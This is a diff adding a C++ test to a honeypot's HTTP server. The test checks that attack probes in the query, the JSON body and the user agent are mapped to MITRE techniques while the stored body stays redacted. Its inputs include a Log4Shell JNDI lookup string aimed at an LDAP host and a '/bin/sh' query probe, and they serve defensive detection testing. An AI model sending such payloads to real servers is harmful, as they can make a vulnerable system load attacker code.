@@ -286,6 +286,28 @@ TEST(HttpServer, PostBodyIsRecordedAndBounded) {
     EXPECT_TRUE(detail.at("body_truncated").get<bool>());
 }
 
+// The mapper saw only the path. An exploit in the query, in a JSON body
+// that is never stored, or a scanner known by its user agent went unmapped.
+TEST(HttpServer, TheQueryBodyAndUserAgentAreMappedToo) {
+    Honeypot honeypot;
+    auto client = client_for(honeypot.port());
+
+    (void)client.Get("/index.php?s=/bin/sh");
+    (void)client.Post("/api", R"({"q":"${jndi:ldap://203.0.113.5/a}"})", "application/json");
+    (void)client.Get("/", httplib::Headers{{"User-Agent", "Mozilla/5.0 zgrab/0.x"}});
+
+    const auto requests = Honeypot::of_type(honeypot.events(), EventType::HttpRequest);
+    ASSERT_EQ(3U, requests.size());
+    std::vector<std::string> techniques;
+    for (const auto& request : requests) {
+        ASSERT_TRUE(request.mitre.has_value()) << request.detail.dump();
+        techniques.push_back(request.mitre.value_or(arapuca::core::Mitre{}).technique_id);
+    }
+    EXPECT_EQ((std::vector<std::string>{"T1190", "T1190", "T1595.002"}), techniques);
+    // The JSON body is still stored redacted: only the technique came out.
+    EXPECT_EQ("[redacted]", requests[1].detail.at("body").get<std::string>());
+}
+
 TEST(HttpServer, AuthorizationHeaderIsRedacted) {
     Honeypot honeypot;
     auto client = client_for(honeypot.port());
